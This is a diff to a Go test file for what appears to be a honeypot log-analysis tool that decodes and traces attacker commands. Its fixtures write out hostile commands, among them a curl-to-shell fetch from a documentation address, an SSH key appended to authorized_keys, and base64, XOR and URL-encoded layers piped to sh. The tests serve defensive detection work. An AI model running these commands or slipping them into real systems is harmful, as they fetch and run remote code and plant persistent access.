@@ -2,6 +2,7 @@ package main
 
 import (
 	"compress/gzip"
+	"context"
 	"errors"
 	"fmt"
 	"os"
@@ -87,11 +88,11 @@ func TestLabWhoUses(t *testing.T) {
 	z.Close()
 	old.Close()
 	os.WriteFile(lures, []byte(labLureLine("198.51.100.5", "redis", "payload", "echo "+b64(gz(use))+" | sh")+labLureLine("198.51.100.6", "docker", "create", "alpine | "+use+" | mounts /")), 0o640)
-	others, checked := labWhoUses(shell, lures, "c4d91a", map[string]bool{"198.51.100.6": true})
+	others, checked := labWhoUses(context.Background(), shell, lures, "c4d91a", nil, func(ip string) bool { return ip == "198.51.100.6" })
 	if others != 3 || checked != 5 {
 		t.Errorf("%d others of %d, want 3 of 5", others, checked)
 	}
-	if o, c := labWhoUses(filepath.Join(dir, "none"), "", "c4d91a", nil); o != 0 || c != 0 {
+	if o, c := labWhoUses(context.Background(), filepath.Join(dir, "none"), "", "c4d91a", nil, func(string) bool { return false }); o != 0 || c != 0 {
 		t.Errorf("without logs: %d of %d", o, c)
 	}
 }
@@ -121,7 +122,7 @@ func labBoard(t *testing.T, n, use int, extra string, scripts ...string) *brain 
 
 func labAsk(t *testing.T, b *brain, a, c, frag string) labAnswer {
 	t.Helper()
-	r, err := b.labTrace(a, c, frag)
+	r, err := b.labTrace(context.Background(), a, c, frag)
 	if err != nil {
 		t.Fatalf("%s-%s %q: %v", a, c, frag, err)
 	}
@@ -152,13 +153,13 @@ func TestLabTraceAnswers(t *testing.T) {
 		}
 	}
 	b := labBoard(t, 0, 0, "", x, y)
-	if _, err := b.labTrace("a", "b", "c4d91a"); !errors.Is(err, errLabInput) || len(b.lab.Links) != 0 {
+	if _, err := b.labTrace(context.Background(), "a", "b", "c4d91a"); !errors.Is(err, errLabInput) || len(b.lab.Links) != 0 {
 		t.Errorf("without logs nothing can hold: %v", err)
 	}
-	if _, err := b.labTrace("a", "a", "c4d91a"); !errors.Is(err, errLabInput) {
+	if _, err := b.labTrace(context.Background(), "a", "a", "c4d91a"); !errors.Is(err, errLabInput) {
 		t.Errorf("a piece with itself: %v", err)
 	}
-	if _, err := b.labTrace("a", "gone", "c4d91a"); !errors.Is(err, errLabGone) {
+	if _, err := b.labTrace(context.Background(), "a", "gone", "c4d91a"); !errors.Is(err, errLabGone) {
 		t.Errorf("a closed piece: %v", err)
 	}
 }
@@ -275,7 +276,7 @@ func TestLabTraceDoesNotBlock(t *testing.T) {
 	}
 	done := make(chan error)
 	go func() {
-		_, err := b.labTrace("a", "b", "c4d91a")
+		_, err := b.labTrace(context.Background(), "a", "b", "c4d91a")
 		done <- err
 	}()
 	w, err := os.OpenFile(b.cfg.BeelzebubLog, os.O_WRONLY, 0) // waits for the reader
@@ -289,5 +290,67 @@ func TestLabTraceDoesNotBlock(t *testing.T) {
 	w.Close()
 	if err := <-done; !errors.Is(err, errLabGone) || b.lab.XP != 0 || len(b.lab.Links) != 0 {
 		t.Errorf("%v, %+v", err, b.lab.Links)
+	}
+}
+
+// Whatever the operator can open by hand, the count must open in the logs too:
+// or a fragment everybody uses would look unique.
+func TestLabTraceOpensWhatTheOperatorOpened(t *testing.T) {
+	script := "curl http://203.0.113.5/c4d91a/x | sh"
+	xor := []byte(script)
+	for i := range xor {
+		xor[i] ^= 77
+	}
+	four := script
+	for range 4 {
+		four = b64(four)
+	}
+	esc := ""
+	for _, c := range []byte(script) {
+		esc += fmt.Sprintf("%%%02x", c)
+	}
+	for name, c := range map[string]struct {
+		cmd   string
+		step  int
+		chain []string
+	}{
+		"after a longer key": {`echo "ssh-rsa ` + strings.Repeat("QUJDQ1Vx", 30) + ` a" >> .ssh/authorized_keys; echo ` + b64(script) + ` | base64 -d | sh`, 1, []string{"base64"}},
+		"the shorter of two": {"echo " + b64(strings.Repeat("sleep 100; ", 20)) + " | base64 -d | sh; echo " + b64(script) + " | base64 -d | sh", 1, []string{"base64"}},
+		"url":                {"python3 -c " + esc, 0, []string{"url"}},
+		"xor":                {"echo " + b64(string(xor)) + " | base64 -d | ./x", 0, []string{"base64", "xor:77"}},
+		"four layers":        {"echo " + four + " | ./x", 0, []string{"base64", "base64", "base64", "base64"}},
+	} {
+		b := labBoard(t, 100, 60, c.cmd, "x", "y")
+		for i, f := range b.lab.Finds {
+			f.Steps = labSteps(c.cmd)
+			if _, err := b.labDecode(f.ID, c.step, c.chain, false); err != nil {
+				t.Fatalf("%s %d: %v", name, i, err)
+			}
+		}
+		if r := labAsk(t, b, "a", "b", "c4d91a"); r.Kind != "many" || r.Others != 60 {
+			t.Errorf("%s: %+v, want 60 others", name, r)
+		}
+	}
+}
+
+func TestLabTraceIgnoresOurselves(t *testing.T) {
+	b := labBoard(t, 100, 1, "curl c4d91a", "curl c4d91a", "wget c4d91a")
+	b.allowIPs = map[string]bool{"203.0.113.100": true}
+	if r := labAsk(t, b, "a", "b", "c4d91a"); r.Kind != "holds" || r.Checked != 99 {
+		t.Errorf("the operator is no attacker: %+v", r)
+	}
+	for _, w := range []string{"exploit", "upload", "heist", "payload"} {
+		if !labCommon(w) {
+			t.Errorf("%s is our own word", w)
+		}
+	}
+}
+
+func TestLabTraceStopsWithTheRequest(t *testing.T) {
+	b := labBoard(t, 100, 0, "", "curl c4d91a", "wget c4d91a")
+	ctx, cancel := context.WithCancel(context.Background())
+	cancel()
+	if _, err := b.labTrace(ctx, "a", "b", "c4d91a"); err == nil || len(b.lab.Links) != 0 || b.lab.XP != 0 {
+		t.Errorf("%v %+v", err, b.lab.Links)
 	}
 }
